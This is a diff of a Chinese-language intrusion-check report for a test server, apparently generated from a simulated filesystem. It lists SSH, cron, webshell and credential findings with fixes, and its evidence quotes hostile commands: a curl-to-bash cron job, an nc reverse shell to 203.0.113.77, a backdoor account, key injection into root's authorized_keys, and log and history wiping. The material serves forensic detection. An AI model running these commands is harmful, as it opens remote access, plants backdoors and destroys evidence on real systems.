@@ -7,9 +7,9 @@
 > crontab 这些是 Linux 上才有的，在 Windows 上跑会显示「读不到」。
 > 真实 Linux 机器上跑出来的报告比这份完整。
 
-生成时间：2026-11-29 21:31:06　·　工具版本 v1.0.1
+生成时间：2026-12-18 23:21:40　·　工具版本 v1.1.0
 
-结论：最高级别 **严重**　严重 4 项　高 5 项　中 9 项　低 1 项　信息 2 项
+结论：最高级别 **严重**　严重 3 项　高 7 项　中 10 项　信息 3 项
 
 > 本报告由**只读**脚本生成：只读取文件、列目录、看属性、读 /proc，
 > 没有写入、修改、删除任何内容，也没有向网络发起任何连接。
@@ -17,18 +17,20 @@
 ## 机器概况
 
 - **主机名**：web-prod-01
-- **脚本版本**：服务器入侵痕迹体检 v1.0.1
-- **脚本 SHA256**：bd26671776a551395307914c2be9657edbb20348cfacc03f93cc241d1f9bfaf3
+- **脚本版本**：服务器入侵痕迹体检 v1.1.0
+- **脚本 SHA256**：e722885a027b974e92ea9c75676f32d072e70f56a5da6c64b5cf7dfa16984b9d
 - **运行身份**：普通用户（读不到他人家目录，部分检查会跳过）
 - **系统**：Ubuntu 22.04.4 LTS
 - **检查的 authorized_keys 文件数**：2
-- **认证日志文件**：/var/log\auth.log
+- **认证日志文件**：C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\log\auth.log
 - **日志中成功登录次数**：2
 - **日志中失败登录次数**：1
 - **检查的定时任务文件数**：1
 - **检查的 systemd 单元数**：1
-- **网站根目录**：/var/www
+- **网站根目录**：C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www
 - **扫描的代码文件数**：5
+- **检查的命令历史文件数**：2
+- **命令历史里命中的可疑命令数**：8
 
 ## 一、基本信息
 
@@ -49,19 +51,19 @@
 其他用户可读这个文件，就能拿到你的登录凭据；可写则别人能加自己的 key。
 
 ```
-路径：/home/deploy\.ssh\authorized_keys
+路径：C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh\authorized_keys
 当前权限：0666
 应为：600（目录 700）
 ```
 
-**下一步**：chmod 700 /home/deploy\.ssh && chmod 600 /home/deploy\.ssh\authorized_keys
+**下一步**：chmod 700 C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh && chmod 600 C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh\authorized_keys
 
 ### 🟡 中危　deploy 有一条未加限制的公钥
 
 没有 from= / command= 限制，意味着**任何地方**拿到这台机器私钥的人都能登录，也无法从日志里看出是哪把 key。
 
 ```
-/home/deploy\.ssh\authorized_keys 第 1 行
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh\authorized_keys 第 1 行
 指纹：SHA256:SVxb2tsOZTcLfyQY4eAJHiTRswHrgpgUD0nBUeBy9VY
 注释：alice@laptop
 ```
@@ -73,7 +75,7 @@
 没有 from= / command= 限制，意味着**任何地方**拿到这台机器私钥的人都能登录，也无法从日志里看出是哪把 key。
 
 ```
-/home/deploy\.ssh\authorized_keys 第 2 行
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh\authorized_keys 第 2 行
 指纹：SHA256:wC0SCWFgrsGyQhbOzuJIlMrGzdmWvM3oYMi6/CiSMsY
 注释：root@localhost
 ```
@@ -85,19 +87,19 @@
 其他用户可读这个文件，就能拿到你的登录凭据；可写则别人能加自己的 key。
 
 ```
-路径：/var/www\.ssh\authorized_keys
+路径：C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh\authorized_keys
 当前权限：0666
 应为：600（目录 700）
 ```
 
-**下一步**：chmod 700 /var/www\.ssh && chmod 600 /var/www\.ssh\authorized_keys
+**下一步**：chmod 700 C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh && chmod 600 C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh\authorized_keys
 
 ### 🟡 中危　www-data 有一条未加限制的公钥
 
 没有 from= / command= 限制，意味着**任何地方**拿到这台机器私钥的人都能登录，也无法从日志里看出是哪把 key。
 
 ```
-/var/www\.ssh\authorized_keys 第 1 行
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh\authorized_keys 第 1 行
 指纹：SHA256:wC0SCWFgrsGyQhbOzuJIlMrGzdmWvM3oYMi6/CiSMsY
 注释：root@localhost
 ```
@@ -110,8 +112,8 @@
 
 ```
 指纹：SHA256:wC0SCWFgrsGyQhbOzuJIlMrGzdmWvM3oYMi6/CiSMsY
-/home/deploy\.ssh\authorized_keys 第 2 行
-/var/www\.ssh\authorized_keys 第 1 行
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.ssh\authorized_keys 第 2 行
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh\authorized_keys 第 1 行
 ```
 
 **下一步**：逐个确认这些位置是否都该保留这把 key，不该留的删掉。
@@ -119,16 +121,6 @@
 ## 三、SSH 服务配置
 
 读的是 /etc/ssh/sshd_config 以及 sshd_config.d/ 下的片段。**注意**：如果配置里有 Include，片段里的值会覆盖主文件里靠前的值——脚本按文件顺序取最后出现的值，和 sshd 实际生效的一致。
-
-### 🔴 严重　允许空密码（permitemptypasswords yes）
-
-空密码账号等于完全裸奔。
-
-```
-配置文件：/etc/ssh/sshd_config 及 1 个片段
-```
-
-**下一步**：设 PermitEmptyPasswords no。
 
 ### 🟠 高危　允许 root 直接登录（permitrootlogin yes）
 
@@ -149,16 +141,6 @@ root 权限最大，一旦被拿下影响面也是最大的。
 ```
 
 **下一步**：确认密钥登录可用后设 PasswordAuthentication no。
-
-### 🔵 低危　开启 X11 转发（x11forwarding yes）
-
-X11 转发在部分实现下可被用来读取他人会话。
-
-```
-配置文件：/etc/ssh/sshd_config 及 1 个片段
-```
-
-**下一步**：设 X11Forwarding no。
 
 ## 四、登录时间线
 
@@ -204,7 +186,7 @@ X11 转发在部分实现下可被用来读取他人会话。
 这些位置是攻击者藏后门最常用的地方。**下载即执行、反向连接、清历史**这三类尤其要命。
 
 ```
-crontab /var/spool\cron\crontabs\deploy：*/5 * * * * curl -s http://198.51.100.23/x.sh | bash　（curl 下载内容直接交给 shell 执行）
+crontab C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\spool\cron\crontabs\deploy：*/5 * * * * curl -s http://198.51.100.23/x.sh | bash　（curl 下载内容直接交给 shell 执行）
 deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 ```
 
@@ -229,7 +211,7 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 **直接读请求参数然后执行的代码，就是 webshell。**攻击者拿到 shell 后第一件事就是往网站目录里丢一个，方便以后远程控制。
 
 ```
-/var/www\app\shell.php　（文件名可疑）
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\app\shell.php　（文件名可疑）
 ```
 
 **下一步**：这些文件几乎可以肯定是入侵者放的。删掉之前先确认：① 把整个目录打包留证；② 检查是否有其他入口能重新生成它；③ **网站后端代码要逐行审一遍**，因为 webshell 只是被放进来的一枚钉子，能放进来说明有个接口能写文件。
@@ -239,7 +221,7 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 这些函数本身不等于漏洞，但**只要有一个函数的输入来自用户**（AI 生成的题目、用户填的答案、提交的代码），它就是命令注入的入口。AI 生成的题目尤其危险——攻击者只要在题目里塞一段指令，模型照着生成，这段内容就会被你的后端直接丢进 shell。
 
 ```
-/var/www\app\judge.py:5　os.system(
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\app\judge.py:5　os.system(
 ```
 
 **下一步**：逐个看这几处的**参数从哪来**：① 来自用户输入 → 必须做沙箱隔离，不能只靠转义；② 来自 AI 输出 → **绝对不能直接进 shell**，必须白名单校验；③ 只拼固定字符串 → 记录下来，不用改。
@@ -249,8 +231,8 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 密钥、凭证、.env 放在 Web 根目录下，等于直接挂在公网上——任何人访问 /.env 或 /.git/config 就能拿到。
 
 ```
-/var/www\.ssh\authorized_keys　（SSH 授权公钥文件，权限 0666）
-/var/www\app\.env　（环境变量文件（常含数据库口令、AI API Key、AWS 密钥），权限 0666）
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\.ssh\authorized_keys　（SSH 授权公钥文件，权限 0666）
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\www\app\.env　（环境变量文件（常含数据库口令、AI API Key、AWS 密钥），权限 0666）
 ```
 
 **下一步**：① 把这些文件移出 Web 根目录；② **假设已经泄露，全部轮换**；③ 配置 Web 服务器禁止访问这些路径。
@@ -264,7 +246,7 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 攻击者在你的服务器上翻的就是这些。**文件在机器上 = 凭证已经泄露过**，哪怕你把文件删了，泄露出去的密钥本身仍然有效。
 
 ```
-/home/deploy\.aws\credentials　（权限 0666）
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\home\deploy\.aws\credentials　（权限 0666）
 ```
 
 **下一步**：① 立刻去云控制台**禁用并重建**这些凭证（删文件没用）；② 检查这些凭证的调用日志（AWS CloudTrail / 阿里云 ActionTrail），看有没有异常调用；③ 改用实例元数据（IMDS）拿临时凭证，不要把长期密钥写在磁盘上。
@@ -278,36 +260,83 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 系统关键配置在入侵窗口内被改过，就是入侵的时间证据。**把这些时间点和登录记录对上**，就能圈出入侵窗口。
 
 ```
-/etc/ld.so.preload　2026-11-20 21:31:06
-/etc/passwd　2026-11-20 21:31:06
-/etc/ssh\sshd_config.d\99-hardening.conf　2026-11-20 21:31:06
-/etc/ssh\sshd_config　2026-11-20 21:31:06
-/etc/systemd\system\backup-agent.service　2026-11-20 21:31:06
-/var/spool\cron\crontabs\deploy　2026-11-20 21:31:06
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\etc\ld.so.preload　2026-12-18 23:21:40
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\etc\passwd　2026-12-18 23:21:40
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\etc\ssh\sshd_config.d\99-hardening.conf　2026-12-18 23:21:40
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\etc\ssh\sshd_config　2026-12-18 23:21:40
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\etc\systemd\system\evil.service　2026-12-18 23:21:40
+C:\Users\qw_20\AppData\Local\Temp\tmpjchcf6d4\fs\var\spool\cron\crontabs\deploy　2026-12-18 23:21:40
 ```
 
 **下一步**：逐个确认改动的来源。说不清为什么改的，就是被入侵的证据。
+
+## 十、命令历史（攻击者都干了什么）
+
+前面几节告诉你「现在还留着什么」。这一节看的是**攻击者拿到 shell 之后干了什么**——命令历史是他自己留下的记录。
+
+### 🟠 高危　命令历史里有清理痕迹的迹象
+
+这些命令的作用是**销毁自己的操作记录**。正常运维很少做这些事；如果确实有人清理过历史，那本身就是一个很强的信号——**说明有人不想让你看到他干了什么**。
+
+```
+root/.bash_history 第 1 行：unset HISTFILE　（取消 HISTFILE：关掉历史记录）
+deploy/.bash_history 第 8 行：history -c　（清空命令历史）
+deploy/.bash_history 第 9 行：rm -rf /var/log/*.gz　（删日志目录）
+```
+
+**下一步**：先别删历史文件，原样留一份做证据（`cp ~/.bash_history ~/bash_history.bak`）。然后查清楚这些命令是用哪个账号跑的——是不是 root。
+
+### 🟠 高危　命令历史里有 3 条明显可疑的命令
+
+下面这些命令几乎只出现在入侵者的机器上：下载内容直接执行、反连、给文件加 SUID、往 authorized_keys 里塞东西。**每一条都需要人工核实**——确认是不是你自己或同事跑过。
+
+```
+deploy/.bash_history 第 3 行：curl -s http://198.51.100.23/p.sh -o /tmp/p.sh　（往临时目录落文件）
+deploy/.bash_history 第 5 行：nc -e /bin/sh 203.0.113.77 4444　（nc -e：反弹 shell 的经典写法）
+deploy/.bash_history 第 6 行：echo ssh-ed25519 AAAAFAKEKEY >> /root/.ssh/authorized_keys　（往 authorized_keys 里写东西）
+```
+
+**下一步**：逐条确认是不是你们自己的操作。是 → 记下来就跳过；不是 → 顺着命令里的 URL、IP、文件路径继续找落地文件，并**假定这台机器已经失陷**。
+
+### 🟡 中危　命令历史里有 2 条需要人工核实的命令
+
+这些命令**运维也可能正常执行**（建账号、往别的机器传文件），单看一条说明不了任何问题。但成串出现、或者出现在你没预期的账号下，就值得追一下。
+
+```
+root/.bash_history 第 2 行：useradd -m backdoor　（新增账号）
+deploy/.bash_history 第 7 行：ssh root@10.0.0.9　（SSH 到某个 IP：横向移动迹象（用主机名的日常运维不算））
+```
+
+**下一步**：对着每一行问自己：这台机器上这个账号，有权限做这件事吗？没有的话——这就是提权或横向移动的线索。
+
+### ⚪ 提示　命令历史是可能被清理掉的证据，别把「没查到」当成「没发生」
+
+命令历史有三个硬伤：① 攻击者一条 `history -c` 就能抹掉；② 非交互执行的命令（脚本、反弹 shell）根本不写进历史；③ 用户注销时历史才落盘，机器异常重启就丢了。
+
+**下一步**：这一节查不到东西，**不能作为「没被入侵」的依据**。判断还是要回到登录日志里的公钥指纹——日志记得住被删掉的东西。
 
 ## 行动清单（按优先级）
 
 1. **[高] 允许 root 直接登录（permitrootlogin yes）**
    - 设 PermitRootLogin no，日常用普通账号 + sudo 提权。
-2. **[严重] 允许空密码（permitemptypasswords yes）**
-   - 设 PermitEmptyPasswords no。
-3. **[高] 有 1 把公钥被用于登录过，但现在不在任何 authorized_keys 里**
+2. **[高] 有 1 把公钥被用于登录过，但现在不在任何 authorized_keys 里**
    - 把这些指纹列进黑名单。如果其中一把是你自己的 key，说明有人复制过你的私钥——立刻在所有机器上换掉这把 key。
-4. **[高] 持久化位置里有 2 处可疑命令**
+3. **[高] 持久化位置里有 2 处可疑命令**
    - 逐条确认每一处是不是你自己写的。是 → 留着；不是 → 立刻删掉整行，并顺着 ExecStart / 命令里的路径继续找落地文件。
-5. **[严重] /etc/ld.so.preload 非空**
+4. **[严重] /etc/ld.so.preload 非空**
    - 正常机器这个文件应该是空的或不存在。确认内容，把里面指向的 .so 文件找出来分析，同时用干净镜像重装最保险。
-6. **[严重] 网站目录里有 1 处 webshell 特征**
+5. **[严重] 网站目录里有 1 处 webshell 特征**
    - 这些文件几乎可以肯定是入侵者放的。删掉之前先确认：① 把整个目录打包留证；② 检查是否有其他入口能重新生成它；③ **网站后端代码要逐行审一遍**，因为 webshell 只是被放进来的一枚钉子，能放进来说明有个接口能写文件。
-7. **[高] 代码里有 1 处危险函数调用**
+6. **[高] 代码里有 1 处危险函数调用**
    - 逐个看这几处的**参数从哪来**：① 来自用户输入 → 必须做沙箱隔离，不能只靠转义；② 来自 AI 输出 → **绝对不能直接进 shell**，必须白名单校验；③ 只拼固定字符串 → 记录下来，不用改。
-8. **[高] 网站根目录里有 2 个敏感文件**
+7. **[高] 网站根目录里有 2 个敏感文件**
    - ① 把这些文件移出 Web 根目录；② **假设已经泄露，全部轮换**；③ 配置 Web 服务器禁止访问这些路径。
-9. **[严重] 发现 1 个云凭证文件**
+8. **[严重] 发现 1 个云凭证文件**
    - ① 立刻去云控制台**禁用并重建**这些凭证（删文件没用）；② 检查这些凭证的调用日志（AWS CloudTrail / 阿里云 ActionTrail），看有没有异常调用；③ 改用实例元数据（IMDS）拿临时凭证，不要把长期密钥写在磁盘上。
+9. **[高] 命令历史里有清理痕迹的迹象**
+   - 先别删历史文件，原样留一份做证据（`cp ~/.bash_history ~/bash_history.bak`）。然后查清楚这些命令是用哪个账号跑的——是不是 root。
+10. **[高] 命令历史里有 3 条明显可疑的命令**
+   - 逐条确认是不是你们自己的操作。是 → 记下来就跳过；不是 → 顺着命令里的 URL、IP、文件路径继续找落地文件，并**假定这台机器已经失陷**。
 
 另外，**无论清单里有多少条**：
 
@@ -318,4 +347,4 @@ deploy/.bashrc：history -c　（清空命令历史（销毁痕迹））
 
 ---
 
-脚本 SHA256：`bd26671776a551395307914c2be9657edbb20348cfacc03f93cc241d1f9bfaf3`　（用它确认你跑的是哪一份）
+脚本 SHA256：`e722885a027b974e92ea9c75676f32d072e70f56a5da6c64b5cf7dfa16984b9d`　（用它确认你跑的是哪一份）
